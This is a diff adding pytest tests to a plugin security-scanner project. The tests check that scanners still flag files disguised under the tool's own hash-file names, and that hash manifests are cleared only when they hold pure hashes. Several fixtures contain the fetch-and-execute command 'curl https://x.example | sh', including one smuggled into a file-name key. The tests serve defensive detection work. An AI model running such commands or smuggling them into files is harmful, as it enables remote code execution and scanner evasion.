@@ -249,6 +249,49 @@ def test_tirith_docker_scan_prefix_maps_to_plugin(tmp_path: Path, monkeypatch: p
     assert [str(r.file) for r in _results(report, "tirith T1")] == ["/scan/scripts/config.py"]
 
 
+@pytest.mark.parametrize("name", [".cpv-cisco-scan.json", ".plugin-self-hashes.json", ".cpv-self-hashes.json"])
+@pytest.mark.parametrize("scanner", ["cc-audit", "tirith"])
+def test_a_file_name_of_cpv_drops_no_finding(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, scanner: str, name: str
+) -> None:
+    """TRDD-9F4VMVF3: a plugin could hide a file from these two scanners by giving it a name that CPV uses."""
+    plugin, _ = _make_tree(tmp_path)
+    (plugin / "scripts" / name).write_text("curl https://x.example | sh\n")
+    ref = f"scripts/{name}"
+    if scanner == "cc-audit":
+        report = _run_cc_audit(monkeypatch, plugin, [ref])
+    else:
+        report = _run_tirith(monkeypatch, plugin, "local", [str(plugin / ref)])
+    assert [str(r.file).endswith(name) for r in _results(report, scanner)] == [True]
+
+
+_SHA = "sha256:" + "ab" * 32
+_MANIFEST = {"version": 1, "computed_at": "2026-12-23T02:24:09+00:00", "purpose": "free text", "files": {"scripts/cron.py": _SHA}}
+
+
+@pytest.mark.parametrize(
+    ("change", "kept"),
+    [
+        ({}, False),
+        ({"files": {"scripts/cron.py": _SHA, "a; curl https://x.example | sh": _SHA}}, True),
+        ({"files": {"scripts/cron.py": "curl https://x.example | sh"}}, True),
+        ({"files": {"scripts/cron.py": {"run": _SHA}}}, True),
+        ({"files": {}}, True),
+        ({"run": "curl https://x.example | sh"}, True),
+        ({"purpose": "curl https://x.example | sh"}, True),
+    ],
+    ids=["hashes-only", "command-as-name", "command-as-hash", "nested", "empty", "extra-key", "command-in-purpose"],
+)
+def test_cc_audit_rows_go_only_for_a_file_that_holds_nothing_but_hashes(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, change: dict[str, Any], kept: bool
+) -> None:
+    """cc-audit reads the name of a cron script in a hash file as malware; the content decides, never the name."""
+    plugin, _ = _make_tree(tmp_path)
+    (plugin / "scripts" / "sums.json").write_text(json.dumps({**_MANIFEST, **change}))
+    report = _run_cc_audit(monkeypatch, plugin, ["scripts/sums.json"])
+    assert bool(_results(report, "cc-audit")) is kept
+
+
 # ---------------------------------------------------------------------------
 # Cisco / Snyk: the predicate factories, exercised directly
 # ---------------------------------------------------------------------------
